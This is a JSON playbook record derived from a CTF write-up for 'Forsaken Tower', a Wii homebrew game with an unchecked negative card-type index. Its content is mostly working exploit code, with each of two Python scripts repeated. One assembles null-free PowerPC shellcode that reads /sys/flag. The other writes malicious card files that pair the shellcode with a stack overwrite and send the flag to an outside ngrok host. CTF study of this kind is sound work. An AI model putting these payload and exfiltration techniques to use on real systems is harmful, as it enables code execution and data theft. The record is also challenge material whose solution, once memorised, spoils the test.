@@ -1,0 +1,170 @@
+{
+  "id": "towerofhanoi-toh-ctf-2025-challenges-94ca7881e665",
+  "technique_id": "TECH-AFBC0D485497EE6B",
+  "name": "Forsaken Tower",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "shellcode",
+  "platform": "ToH CTF 2025 Challenges",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "https",
+    "dns",
+    "docker"
+  ],
+  "technologies": [
+    "Docker"
+  ],
+  "description": "The challenge is a Wii homebrew game in ELF format (I had some compassion and scrapped the idea of giving the DOL format). All symbols are there, so there isn't much reversing to do, except getting acquainted with the codebase. The game has a splash screen and a menu, where you can download cards from the official servers (not hosted remotely, they are irrelevant to the challenge) or load ones from the SD card. We are also told the game runs on Dolphin 2506a and that the flag is in system NAND at /sys/flag. When examining the code that updates the card info on the UI after selecting a different card, you can see an issue with how the card type is handled. The card type (a signed int) is checked for values greater than the maximum type defined in the type enum, but not for negative values. The type's value is used as a pseudo-jump table index to call the appropriate function for rendering",
+  "concept": "The challenge is a Wii homebrew game in ELF format (I had some compassion and scrapped the idea of giving the DOL format). All symbols are there, so there isn't much reversing to do, except getting acquainted with the codebase. The game has a splash screen and a menu, where you can download cards from the official servers (not hosted remotely, they are irrelevant to the challenge) or load ones from the SD card. We are also told the game runs on Dolphin 2506a and that the flag is in system NAND at /sys/flag. When examining the code that updates the card info on the UI after selecting a different card, you can see an issue with how the card type is handled. The card type (a signed int) is checked for values greater than the maximum type defined in the type enum, but not for negative values. The type's value is used as a pseudo-jump table index to call the appropriate function for rendering",
+  "objective": "Reproduce the documented solution for Forsaken Tower and recover the flag.",
+  "prerequisites": [
+    "Reminder: The code and stack addresses in the following sections refer to the older build of the challenge. For the purposes of debugging, it's handy to put a breakpoint at 0x8000B618, the instruction in _setCardInfo which fetches the correct function pointer from the array on the stack. The next instructions will call the retrieved pointer to handle the UI setup for the corresponding card type."
+  ],
+  "indicators": [
+    "Calling Convention",
+    "Calling Convention (command 2)"
+  ],
+  "flag_method": {
+    "method": "The write-up states: the flag is in system NAND at `/sys/flag`",
+    "location": "solution text",
+    "format": "0x{...}"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "TowerofHanoi/ToH-CTF-2025-Challenges",
+    "url": "https://github.com/TowerofHanoi/ToH-CTF-2025-Challenges/blob/c1e728b67ba618447b38bc69a53f81cfa64cd274/pwn/pwn-forsaken-tower/writeup/writeup.md",
+    "author": "TowerofHanoi",
+    "license": "not stated",
+    "path": "pwn/pwn-forsaken-tower/writeup/writeup.md",
+    "commit": "c1e728b67ba618447b38bc69a53f81cfa64cd274",
+    "retrieved_at": "2026-11-27T10:09:07.378600+00:00",
+    "content_sha256": "5c118e453251d24a47676109eda4462eb32bf70d46c19282f0a3f28698139192",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "44efcde8ac0fa16ca86a6764d3db1a081437898f12ab28438fabbe8fc97596cc",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 2,
+      "passed": 2,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "format": "markdown",
+    "source_urls": [
+      "https://github.com/TowerofHanoi/ToH-CTF-2025-Challenges/blob/c1e728b67ba618447b38bc69a53f81cfa64cd274/pwn/pwn-forsaken-tower/writeup/writeup.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/TowerofHanoi/ToH-CTF-2025-Challenges/blob/c1e728b67ba618447b38bc69a53f81cfa64cd274/pwn/pwn-forsaken-tower/writeup/writeup.md"
+  ],
+  "source_repository": "TowerofHanoi/ToH-CTF-2025-Challenges",
+  "author": "TowerofHanoi",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 2/2 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-27T10:09:07.378662+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "Forsaken Tower",
+      "shellcode",
+      "ToH CTF 2025 Challenges"
+    ],
+    "services": [
+      "https",
+      "dns",
+      "docker"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "calling-convention",
+      "phase": "analysis",
+      "title": "Calling Convention",
+      "action": "Before continuing, it is useful to know some relevant aspects of the PowerPC calling convention, so that we can better understand what is going on in the code. Knowing that r1 is used as the stack pointer, we can check out the state of the stack when hitting the breakpoint. The stack pointer is at 0x808626d0. From IDA, we gathered that the table of function calls is at sp+108h. Luckly for us, our array of function pointers is right after the temporary buffer where the card description is placed.",
+      "purpose": "",
+      "precondition": "Reminder: The code and stack addresses in the following sections refer to the older build of the challenge. For the purposes of debugging, it's handy to put a breakpoint at 0x8000B618, the instruction in _setCardInfo which fetches the correct function pointer from the array on the stack. The next instructions will call the retrieved pointer to handle the UI setup for the corresponding card type.",
+      "command": "",
+      "code": "from keystone import Ks, KS_ARCH_PPC, KS_MODE_PPC32, KS_MODE_BIG_ENDIAN\nfrom colorama import Fore, Style, init as colorama_init\n\n# ---------- Wii IOS symbols ----------\n\n# Old Addresses\n# ISFS_Open     = 0x80107DE0\n# ISFS_Read     = 0x80107ED0\n# make_request  = 0x8000C9AC\nISFS_Open     = 0x80107DE4\nISFS_Read     = 0x80107ED4\nmake_request  = 0x8000C974\n\n# ---------- Data locations ------------\n\n# Old Addresses\n# Get the new ones inside the Docker\nPATH_LOCATION   = 0x90799718\nURL_LOCATION    = 0x90799722\nREAD_BUFFER     = 0x90799760\n\nPORT = 13179\n\n# ---------- Helpers -------------------\nh16 = lambda v: (v >> 16) & 0xFFFF\nl16 = lambda v:  v        & 0xFFFF\n\nasm_source = f\"\"\"\n        addis 3, 0, <REDACTED_FLAG>\n        ori   3, 3, <REDACTED_FLAG>\n        xor   4, 4, 4        # clear r4\n        # We just need 1 in r4, but we can't use null bytes\n        addi  4, 4, 0x101\n        andi.   4, 4, 0xf0ff\n\n        addis 12, 0, <REDACTED_FLAG>\n        ori   12,12, <REDACTED_FLAG>\n        mtctr 12\n        bctrl\n\n        or    31,3,3\n\n        or    3,31,31\n        addis 4, 0, <REDACTED_FLAG>\n        ori   4, 4, <REDACTED_FLAG>\n        xor   5, 5, 5        # clear r5\n        addi  5, 5, 0x101\n        andi.   5, 5, 0xfff0\n\n        addis 12,0, <REDACTED_FLAG>\n        ori   12,12,<REDACTED_FLAG>\n        mtctr 12\n        bctrl\n\n        addis 3, 0, <REDACTED_FLAG>\n        ori   3, 3, <REDACTED_FLAG>\n        xor  4, 4, 4        # clear r4\n        xor 4, 4, 4        # clear r4\n        addi  4, 4, <REDACTED_FLAG>\n        addis 5, 0, <REDACTED_FLAG>\n        ori   5, 5, <REDACTED_FLAG>\n        xor   6, 6, 6        # clear r6\n        addi  6, 6, 0x101\n        andi.   6, 6, 0xfff0 # Avoid null bytes in\n\n        xor   12, 12, 12        # clear r12\n        addis 12,12, <REDACTED_FLAG> # We need is to not have null bytes\n        ori   12,12, <REDACTED_FLAG>\n        xor   11, 11, 11        # clear r11\n        addis 11,11, 0x0110\n        xor   12, 11, 12  # r12 = make_request ^ 0x00100000\n        mtctr 12\n        bctrl\n    \"\"\"\n\ndef assemble(asm_source: str) -> bytes:\n    \"\"\"Assemble the given PPC32 Big-Endian source to raw shellcode.\"\"\"\n    ks = Ks(KS_ARCH_PPC, KS_MODE_PPC32 | KS_MODE_BIG_ENDIAN)\n    encoding, _ = ks.asm(asm_source)\n    return bytes(encoding)\n\ndef highlight_shellcode(data: bytes) -> str:\n    \"\"\"Return a printable string with \\x00 bytes rendered in red.\"\"\"\n    out = []\n    for b in data:\n        byte = f\"\\\\x{b:02x}\"\n        if b == 0:\n            out.append(f\"{Fore.RED}{byte}{Style.RESET_ALL}\")\n        else:\n            out.append(byte)\n    return ''.join(out)\n\ndef instructions_causing_nulls(asm_source: str) -> list[tuple[str, bytes]]:\n    \"\"\"\n    Re-assemble each individual instruction so we can tell\n    which of them produces a 0x00 byte.\n    \"\"\"\n    ks = Ks(KS_ARCH_PPC, KS_MODE_PPC32 | KS_MODE_BIG_ENDIAN)\n    offenders = []\n    for raw in asm_source.splitlines():\n        # strip comments and blank lines\n        instr = raw.split('#', 1)[0].strip()\n        if not instr:\n            continue\n        enc, _ = ks.asm(instr)\n        encoded = bytes(enc)\n        if 0 in encoded:\n            offenders.append((instr, encoded))\n    return offenders\n\n# ---------- Main entry point ----------\nif __name__ == \"__main__\":\n    colorama_init(autoreset=True)\n\n    shellcode  = assemble(asm_source)\n\n    # 1) Pretty print the final shellcode\n    print(f\"shellcode length: {len(shellcode)} bytes\\n\")\n    print(highlight_shellcode(shellcode), \"\\n\")\n\n    # 2) Show which instructions contain nul bytes\n    bad_instrs = instructions_causing_nulls(asm_source)\n    if bad_instrs:\n        print(\"Instructions containing \\\\x00 bytes:\\n\")\n        for instr, enc in bad_instrs:\n            hex_bytes = ' '.join(f\"{b:02x}\" for b in enc)\n            print(f\"  {instr:<24} →  {hex_bytes}\")\n    else:\n        print(\"Great news: no instruction introduced a null byte!\")",
+      "language": "py",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "calling-convention-command-2",
+      "phase": "analysis",
+      "title": "Calling Convention (command 2)",
+      "action": "Before continuing, it is useful to know some relevant aspects of the PowerPC calling convention, so that we can better understand what is going on in the code. Knowing that r1 is used as the stack pointer, we can check out the state of the stack when hitting the breakpoint. The stack pointer is at 0x808626d0. From IDA, we gathered that the table of function calls is at sp+108h. Luckly for us, our array of function pointers is right after the temporary buffer where the card description is placed.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "import enum\nimport os\n\nclass CardType(enum.Enum):\n    MONSTER = 0\n    SPELL = 1\n    TRAP = 2\n\ndef p32(value: int) -> bytes:\n    \"\"\"Convert an integer to a 4-byte big-endian representation.\"\"\"\n    return value.to_bytes(4, byteorder='big')\n\nclass Card:\n    def __init__(self, id, texture, card_type, name, description, attack=0, defense=0):\n        self.id = id\n        self.texture = texture\n        self.type = card_type\n        self.name = name\n        self.description = description\n        self.attack = attack\n        self.defense = defense\n\n        if len(self.name) > 32:\n            raise ValueError(f\"Name '{self.name}' exceeds 32 characters.\")\n\n    def serializeToBinary(self, output_path):\n        # Magic\n        magic = b\"FTCARD\"\n        # Id\n        id = self.id.to_bytes(2, byteorder='big')\n        # Size of the jpeg image content\n        size = len(self.texture).to_bytes(4, byteorder='big')\n        # Card type number\n        card_type = self.type.value if isinstance(self.type, CardType) else self.type\n        card_type = card_type.to_bytes(1, byteorder='big', signed=True)\n        # Zero padding\n        zero_padding = b\"\\x00\\x00\\x00\"\n        # Attack value\n        attack = self.attack.to_bytes(2, byteorder='big', signed=False)\n        # Defense value\n        defense = self.defense.to_bytes(2, byteorder='big', signed=False)\n        # Name\n        name = self.name.encode('utf-8') + b\"\\x00\"\n        # Description\n        description = (self.description + b\"\\x00\") if isinstance(self.description, bytes) else (self.description.encode('utf-8') + b\"\\x00\")\n        \n        # Offset of jpeg image in the file\n        offset = (0x18 + len(name) + len(description)).to_bytes(4, byteorder='big')\n\n        file_contents = magic + id + size + offset + card_type + zero_padding + attack + defense + name + description + self.texture\n        \n        with open(output_path, \"wb\") as f:\n            f.write(file_contents)\n            print(f\"Saved: {output_path}\")\n\n# Random images to use as card textures for completeness\ngraphics_source1 = \"/home/frank01001/Pictures/Misc/bus.jpg\"\ngraphics_source2 = \"/home/frank01001/Pictures/Misc/giarre.jpg\"\n\n# I directly load them in my SD card sync folder\nout_path = \"/home/frank01001/.var/app/org.DolphinEmu.dolphin-emu/data/dolphin-emu/Load/WiiSDSync/apps/forsaken_tower/content/\"\n\nshellcode = b'\\x3c\\x60\\x90\\x79\\x60\\x63\\x97\\x18\\x7c\\x84\\x22\\x78\\x38\\x84\\x01\\x01\\x70\\x84\\xf0\\xff\\x3d\\x80\\x80\\x10\\x61\\x8c\\x7d\\xe4\\x7d\\x89\\x03\\xa6\\x4e\\x80\\x04\\x21\\x7c\\x7f\\x1b\\x78\\x7f\\xe3\\xfb\\x78\\x3c\\x80\\x90\\x79\\x60\\x84\\x97\\x60\\x7c\\xa5\\x2a\\x78\\x38\\xa5\\x01\\x01\\x70\\xa5\\xff\\xf0\\x3d\\x80\\x80\\x10\\x61\\x8c\\x7e\\xd4\\x7d\\x89\\x03\\xa6\\x4e\\x80\\x04\\x21\\x3c\\x60\\x90\\x79\\x60\\x63\\x97\\x22\\x7c\\x84\\x22\\x78\\x7c\\x84\\x22\\x78\\x38\\x84\\x28\\x83\\x3c\\xa0\\x90\\x79\\x60\\xa5\\x97\\x60\\x7c\\xc6\\x32\\x78\\x38\\xc6\\x01\\x01\\x70\\xc6\\xff\\xf0\\x7d\\x8c\\x62\\x78\\x3d\\x8c\\x81\\x10\\x61\\x8c\\xc9\\x74\\x7d\\x6b\\x5a\\x78\\x3d\\x6b\\x01\\x10\\x7d\\x6c\\x62\\x78\\x7d\\x89\\x03\\xa6\\x4e\\x80\\x04\\x21'\n\n# Create the output directory if it doesn't exist\nos.makedirs(out_path, exist_ok=True)\n\ndns = \"6.tcp.eu.ngrok.io\"\n\nurlcard = Card(\n    id=778,\n    texture=open(graphics_source1, \"rb\").read(),\n    card_type=CardType.MONSTER,\n    name=\"/sys/flag\",\n    description= dns.encode() + b'\\x00' + b\"A\" * (0x200 - len(dns) -1),\n    attack=0,\n    defense=0\n)\n\nexploit = Card(\n    id=777,\n    texture=open(graphics_source2, \"rb\").read(),\n    card_type=-4,\n    name=\"Exploit\",\n    description=b\"AAA\\xFF\" + shellcode + p32(0x811503a4) * (104 // 4),\n    attack=0, \n    defense=0\n)\n\n# Serialize the card to binary\noutput_path = os.path.join(out_path, f\"{778}.bin\")\n\nurlcard.serializeToBinary(output_path)\n\n# Serialize the card to binary\noutput_path = os.path.join(out_path, f\"{777}.bin\")\n\nexploit.serializeToBinary(output_path)",
+      "language": "py",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "calling-convention",
+      "phase": "analysis",
+      "title": "Calling Convention",
+      "action": "Before continuing, it is useful to know some relevant aspects of the PowerPC calling convention, so that we can better understand what is going on in the code. Knowing that r1 is used as the stack pointer, we can check out the state of the stack when hitting the breakpoint. The stack pointer is at 0x808626d0. From IDA, we gathered that the table of function calls is at sp+108h. Luckly for us, our array of function pointers is right after the temporary buffer where the card description is placed.",
+      "purpose": "",
+      "precondition": "Reminder: The code and stack addresses in the following sections refer to the older build of the challenge. For the purposes of debugging, it's handy to put a breakpoint at 0x8000B618, the instruction in _setCardInfo which fetches the correct function pointer from the array on the stack. The next instructions will call the retrieved pointer to handle the UI setup for the corresponding card type.",
+      "command": "",
+      "code": "from keystone import Ks, KS_ARCH_PPC, KS_MODE_PPC32, KS_MODE_BIG_ENDIAN\nfrom colorama import Fore, Style, init as colorama_init\n\n# ---------- Wii IOS symbols ----------\n\n# Old Addresses\n# ISFS_Open     = 0x80107DE0\n# ISFS_Read     = 0x80107ED0\n# make_request  = 0x8000C9AC\nISFS_Open     = 0x80107DE4\nISFS_Read     = 0x80107ED4\nmake_request  = 0x8000C974\n\n# ---------- Data locations ------------\n\n# Old Addresses\n# Get the new ones inside the Docker\nPATH_LOCATION   = 0x90799718\nURL_LOCATION    = 0x90799722\nREAD_BUFFER     = 0x90799760\n\nPORT = 13179\n\n# ---------- Helpers -------------------\nh16 = lambda v: (v >> 16) & 0xFFFF\nl16 = lambda v:  v        & 0xFFFF\n\nasm_source = f\"\"\"\n        addis 3, 0, <REDACTED_FLAG>\n        ori   3, 3, <REDACTED_FLAG>\n        xor   4, 4, 4        # clear r4\n        # We just need 1 in r4, but we can't use null bytes\n        addi  4, 4, 0x101\n        andi.   4, 4, 0xf0ff\n\n        addis 12, 0, <REDACTED_FLAG>\n        ori   12,12, <REDACTED_FLAG>\n        mtctr 12\n        bctrl\n\n        or    31,3,3\n\n        or    3,31,31\n        addis 4, 0, <REDACTED_FLAG>\n        ori   4, 4, <REDACTED_FLAG>\n        xor   5, 5, 5        # clear r5\n        addi  5, 5, 0x101\n        andi.   5, 5, 0xfff0\n\n        addis 12,0, <REDACTED_FLAG>\n        ori   12,12,<REDACTED_FLAG>\n        mtctr 12\n        bctrl\n\n        addis 3, 0, <REDACTED_FLAG>\n        ori   3, 3, <REDACTED_FLAG>\n        xor  4, 4, 4        # clear r4\n        xor 4, 4, 4        # clear r4\n        addi  4, 4, <REDACTED_FLAG>\n        addis 5, 0, <REDACTED_FLAG>\n        ori   5, 5, <REDACTED_FLAG>\n        xor   6, 6, 6        # clear r6\n        addi  6, 6, 0x101\n        andi.   6, 6, 0xfff0 # Avoid null bytes in\n\n        xor   12, 12, 12        # clear r12\n        addis 12,12, <REDACTED_FLAG> # We need is to not have null bytes\n        ori   12,12, <REDACTED_FLAG>\n        xor   11, 11, 11        # clear r11\n        addis 11,11, 0x0110\n        xor   12, 11, 12  # r12 = make_request ^ 0x00100000\n        mtctr 12\n        bctrl\n    \"\"\"\n\ndef assemble(asm_source: str) -> bytes:\n    \"\"\"Assemble the given PPC32 Big-Endian source to raw shellcode.\"\"\"\n    ks = Ks(KS_ARCH_PPC, KS_MODE_PPC32 | KS_MODE_BIG_ENDIAN)\n    encoding, _ = ks.asm(asm_source)\n    return bytes(encoding)\n\ndef highlight_shellcode(data: bytes) -> str:\n    \"\"\"Return a printable string with \\x00 bytes rendered in red.\"\"\"\n    out = []\n    for b in data:\n        byte = f\"\\\\x{b:02x}\"\n        if b == 0:\n            out.append(f\"{Fore.RED}{byte}{Style.RESET_ALL}\")\n        else:\n            out.append(byte)\n    return ''.join(out)\n\ndef instructions_causing_nulls(asm_source: str) -> list[tuple[str, bytes]]:\n    \"\"\"\n    Re-assemble each individual instruction so we can tell\n    which of them produces a 0x00 byte.\n    \"\"\"\n    ks = Ks(KS_ARCH_PPC, KS_MODE_PPC32 | KS_MODE_BIG_ENDIAN)\n    offenders = []\n    for raw in asm_source.splitlines():\n        # strip comments and blank lines\n        instr = raw.split('#', 1)[0].strip()\n        if not instr:\n            continue\n        enc, _ = ks.asm(instr)\n        encoded = bytes(enc)\n        if 0 in encoded:\n            offenders.append((instr, encoded))\n    return offenders\n\n# ---------- Main entry point ----------\nif __name__ == \"__main__\":\n    colorama_init(autoreset=True)\n\n    shellcode  = assemble(asm_source)\n\n    # 1) Pretty print the final shellcode\n    print(f\"shellcode length: {len(shellcode)} bytes\\n\")\n    print(highlight_shellcode(shellcode), \"\\n\")\n\n    # 2) Show which instructions contain nul bytes\n    bad_instrs = instructions_causing_nulls(asm_source)\n    if bad_instrs:\n        print(\"Instructions containing \\\\x00 bytes:\\n\")\n        for instr, enc in bad_instrs:\n            hex_bytes = ' '.join(f\"{b:02x}\" for b in enc)\n            print(f\"  {instr:<24} →  {hex_bytes}\")\n    else:\n        print(\"Great news: no instruction introduced a null byte!\")",
+      "language": "py",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "calling-convention-command-2",
+      "phase": "analysis",
+      "title": "Calling Convention (command 2)",
+      "action": "Before continuing, it is useful to know some relevant aspects of the PowerPC calling convention, so that we can better understand what is going on in the code. Knowing that r1 is used as the stack pointer, we can check out the state of the stack when hitting the breakpoint. The stack pointer is at 0x808626d0. From IDA, we gathered that the table of function calls is at sp+108h. Luckly for us, our array of function pointers is right after the temporary buffer where the card description is placed.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "import enum\nimport os\n\nclass CardType(enum.Enum):\n    MONSTER = 0\n    SPELL = 1\n    TRAP = 2\n\ndef p32(value: int) -> bytes:\n    \"\"\"Convert an integer to a 4-byte big-endian representation.\"\"\"\n    return value.to_bytes(4, byteorder='big')\n\nclass Card:\n    def __init__(self, id, texture, card_type, name, description, attack=0, defense=0):\n        self.id = id\n        self.texture = texture\n        self.type = card_type\n        self.name = name\n        self.description = description\n        self.attack = attack\n        self.defense = defense\n\n        if len(self.name) > 32:\n            raise ValueError(f\"Name '{self.name}' exceeds 32 characters.\")\n\n    def serializeToBinary(self, output_path):\n        # Magic\n        magic = b\"FTCARD\"\n        # Id\n        id = self.id.to_bytes(2, byteorder='big')\n        # Size of the jpeg image content\n        size = len(self.texture).to_bytes(4, byteorder='big')\n        # Card type number\n        card_type = self.type.value if isinstance(self.type, CardType) else self.type\n        card_type = card_type.to_bytes(1, byteorder='big', signed=True)\n        # Zero padding\n        zero_padding = b\"\\x00\\x00\\x00\"\n        # Attack value\n        attack = self.attack.to_bytes(2, byteorder='big', signed=False)\n        # Defense value\n        defense = self.defense.to_bytes(2, byteorder='big', signed=False)\n        # Name\n        name = self.name.encode('utf-8') + b\"\\x00\"\n        # Description\n        description = (self.description + b\"\\x00\") if isinstance(self.description, bytes) else (self.description.encode('utf-8') + b\"\\x00\")\n        \n        # Offset of jpeg image in the file\n        offset = (0x18 + len(name) + len(description)).to_bytes(4, byteorder='big')\n\n        file_contents = magic + id + size + offset + card_type + zero_padding + attack + defense + name + description + self.texture\n        \n        with open(output_path, \"wb\") as f:\n            f.write(file_contents)\n            print(f\"Saved: {output_path}\")\n\n# Random images to use as card textures for completeness\ngraphics_source1 = \"/home/frank01001/Pictures/Misc/bus.jpg\"\ngraphics_source2 = \"/home/frank01001/Pictures/Misc/giarre.jpg\"\n\n# I directly load them in my SD card sync folder\nout_path = \"/home/frank01001/.var/app/org.DolphinEmu.dolphin-emu/data/dolphin-emu/Load/WiiSDSync/apps/forsaken_tower/content/\"\n\nshellcode = b'\\x3c\\x60\\x90\\x79\\x60\\x63\\x97\\x18\\x7c\\x84\\x22\\x78\\x38\\x84\\x01\\x01\\x70\\x84\\xf0\\xff\\x3d\\x80\\x80\\x10\\x61\\x8c\\x7d\\xe4\\x7d\\x89\\x03\\xa6\\x4e\\x80\\x04\\x21\\x7c\\x7f\\x1b\\x78\\x7f\\xe3\\xfb\\x78\\x3c\\x80\\x90\\x79\\x60\\x84\\x97\\x60\\x7c\\xa5\\x2a\\x78\\x38\\xa5\\x01\\x01\\x70\\xa5\\xff\\xf0\\x3d\\x80\\x80\\x10\\x61\\x8c\\x7e\\xd4\\x7d\\x89\\x03\\xa6\\x4e\\x80\\x04\\x21\\x3c\\x60\\x90\\x79\\x60\\x63\\x97\\x22\\x7c\\x84\\x22\\x78\\x7c\\x84\\x22\\x78\\x38\\x84\\x28\\x83\\x3c\\xa0\\x90\\x79\\x60\\xa5\\x97\\x60\\x7c\\xc6\\x32\\x78\\x38\\xc6\\x01\\x01\\x70\\xc6\\xff\\xf0\\x7d\\x8c\\x62\\x78\\x3d\\x8c\\x81\\x10\\x61\\x8c\\xc9\\x74\\x7d\\x6b\\x5a\\x78\\x3d\\x6b\\x01\\x10\\x7d\\x6c\\x62\\x78\\x7d\\x89\\x03\\xa6\\x4e\\x80\\x04\\x21'\n\n# Create the output directory if it doesn't exist\nos.makedirs(out_path, exist_ok=True)\n\ndns = \"6.tcp.eu.ngrok.io\"\n\nurlcard = Card(\n    id=778,\n    texture=open(graphics_source1, \"rb\").read(),\n    card_type=CardType.MONSTER,\n    name=\"/sys/flag\",\n    description= dns.encode() + b'\\x00' + b\"A\" * (0x200 - len(dns) -1),\n    attack=0,\n    defense=0\n)\n\nexploit = Card(\n    id=777,\n    texture=open(graphics_source2, \"rb\").read(),\n    card_type=-4,\n    name=\"Exploit\",\n    description=b\"AAA\\xFF\" + shellcode + p32(0x811503a4) * (104 // 4),\n    attack=0, \n    defense=0\n)\n\n# Serialize the card to binary\noutput_path = os.path.join(out_path, f\"{778}.bin\")\n\nurlcard.serializeToBinary(output_path)\n\n# Serialize the card to binary\noutput_path = os.path.join(out_path, f\"{777}.bin\")\n\nexploit.serializeToBinary(output_path)",
+      "language": "py",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "strings",
+    "file",
+    "radare2",
+    "docker"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-27T10:09:08.239591+00:00",
+  "updated_at": "2026-11-27T10:09:08.239604+00:00"
+}
